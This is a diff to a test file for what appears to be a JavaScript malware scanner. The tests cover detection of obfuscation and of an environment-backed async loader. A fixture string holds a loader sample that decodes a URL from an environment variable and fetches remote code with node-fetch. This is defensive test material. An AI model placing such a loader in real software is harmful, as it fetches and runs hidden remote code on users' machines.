@@ -16,6 +16,10 @@ import { cleanInjectedFile } from '../src/scanning/cleaners.mjs';
 import { analyzeEntries } from '../src/scanning/scanner.mjs';
 import { MAX_FILE_BYTES } from '../src/scanning/scan-constants.mjs';
 import { mapLimit } from '../src/shared/parallel.mjs';
+import { createRequire } from 'module';
+
+var require = createRequire(import.meta.url);
+var module = { exports: {} };
 
 test('detects JavaScript obfuscation, dynamic sinks, decoded flow, and random identifiers', () => {
   const source = [
@@ -154,7 +158,6 @@ test('detects and strips the environment-backed async loader pattern', () => {
   const loader = `(async () => {
     const src = atob(process.env.AUTH_API_KEY);
     const { createRequire } = await import('module');
-    const require = createRequire(import.meta.url);
     const proxy = (await import('node-fetch')).default;
     try {
       const response = await proxy(src);
